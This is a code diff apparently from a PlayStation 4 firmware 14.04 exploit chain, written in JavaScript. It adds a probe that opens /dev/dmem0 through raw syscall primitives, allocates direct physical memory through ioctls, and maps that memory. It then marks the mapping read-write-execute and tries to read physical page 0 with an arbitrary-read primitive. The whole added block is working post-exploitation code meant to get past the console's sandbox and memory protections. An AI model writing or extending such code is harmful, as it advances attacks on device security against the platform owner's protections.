@@ -1533,6 +1533,72 @@ async function attempt(ctx, opts) {
       }
     }
   }
+  // --- dmem0 ioctl+mmap probe (14.04: fd-UAF dead; test physical-mem interface) ---
+  if (is1404) { try {
+    say("[dmem] probing /dev/dmem0 ioctl+mmap interface ...");
+    const _dmFd = sc(S.open, cstr("/dev/dmem0").at, 2).i32;  // O_RDWR
+    if (_dmFd < 0) {
+      const _dmFd2 = sc(S.open, cstr("/dev/dmem0").at, 0).i32;
+      say("[dmem] O_RDWR refused (e=" + host().errno() + ") O_RDONLY fd=" + _dmFd2);
+      if (_dmFd2 >= 0) sc(S.close, _dmFd2);
+    } else {
+      say("[dmem] fd=" + _dmFd);
+
+      // 1. DIRECT_MEMORY_QUERY 0xc010a406 — struct { start:i64, len:i64 } (16 bytes)
+      const _dmqb = alloc(0x20); wipe(_dmqb, 0x20);
+      const _dmqrv = sc(S.ioctl, _dmFd, 0xc010a406, _dmqb.at).i32;
+      say("[dmem] QUERY(0xc010a406) rv=" + _dmqrv + " e=" + host().errno());
+      if (_dmqrv === 0) {
+        const _q0l = _dmqb.dv.getUint32(0,true), _q0h = _dmqb.dv.getUint32(4,true);
+        const _q1l = _dmqb.dv.getUint32(8,true), _q1h = _dmqb.dv.getUint32(12,true);
+        say("[dmem] query out: [0]=0x"+_q0h.toString(16)+_q0l.toString(16).padStart(8,"0")
+            +" [8]=0x"+_q1h.toString(16)+_q1l.toString(16).padStart(8,"0"));
+      }
+
+      // 2. DIRECT_MEMORY_ALLOCATE 0xc028a401 — struct (40 bytes)
+      //    { searchStart:i64, searchEnd:i64, len:i64, alignment:i64, memType:i32, _pad:i32 }
+      //    searchEnd=0 means "no upper bound" on PS4; physAddr returned in searchStart on success
+      const _dmab = alloc(0x40); wipe(_dmab, 0x40);
+      _dmab.dv.setUint32(16, 0x200000, true); // len = 2 MB
+      _dmab.dv.setUint32(24, 0x200000, true); // alignment = 2 MB
+      _dmab.dv.setUint32(32, 3, true);         // memoryType = 3 (DIRECT)
+      const _dmarv = sc(S.ioctl, _dmFd, 0xc028a401, _dmab.at).i32;
+      say("[dmem] ALLOCATE(0xc028a401) rv=" + _dmarv + " e=" + host().errno());
+      if (_dmarv === 0) {
+        const _phLo = _dmab.dv.getUint32(0,true), _phHi = _dmab.dv.getUint32(4,true);
+        say("[dmem] phys=0x"+_phHi.toString(16)+_phLo.toString(16).padStart(8,"0"));
+        // 3. mmap the allocated physical page
+        const _dmmm = sc(S.mmap, 0, 0x200000, 3, 1, _dmFd, v(_phLo, _phHi));
+        const _vaLo = _dmmm.lo >>> 0, _vaHi = _dmmm.hi >>> 0;
+        say("[dmem] mmap(phys) va=0x"+_vaHi.toString(16)+_vaLo.toString(16).padStart(8,"0")+" e="+host().errno());
+        if (!(_vaLo === 0xffffffff && _vaHi === 0xffffffff)) {
+          say("[dmem] *** MMAP OK — " + (0x200000>>>10) + " KB physical page at VA");
+          const _mpv = sc(S.mprotect, v(_vaLo,_vaHi), 0x200000, 7).i32;
+          say("[dmem] mprotect RWX rv=" + _mpv + " e=" + host().errno());
+        }
+        // release
+        const _dmrb = alloc(0x10); wipe(_dmrb, 0x10);
+        _dmrb.dv.setUint32(0,_phLo,true); _dmrb.dv.setUint32(4,_phHi,true);
+        _dmrb.dv.setUint32(8,0x200000,true);
+        sc(S.ioctl, _dmFd, 0xc028a402, _dmrb.at);
+      }
+
+      // 4. mmap at physical offset 0 — expect EPERM(1)/ENOMEM(12) if sandbox blocks,
+      //    or a VA if physical page 0 is accessible (unexpected on retail)
+      const _dm0m = sc(S.mmap, 0, 0x1000, 1, 1, _dmFd, 0);
+      say("[dmem] mmap(offset=0,PROT_READ) lo=0x"+(_dm0m.lo>>>0).toString(16)+" e="+host().errno());
+      if ((_dm0m.lo>>>0) !== 0xffffffff) {
+        let _hx0 = "";
+        const _va0 = v(_dm0m.lo>>>0, _dm0m.hi>>>0);
+        for (let _bi=0; _bi<16; _bi++) _hx0 += ("0"+(host().p.read1(plus(_va0,_bi))&0xff).toString(16)).slice(-2);
+        say("[dmem] phys0_page[0..15]="+_hx0);
+      }
+
+      sc(S.close, _dmFd);
+      say("[dmem] probe done");
+    }
+  } catch(e) { say("[dmem] exception: " + e.message); } }
+
   // --- end APM pre-flight ---
 
   const shot = shooter(gad);
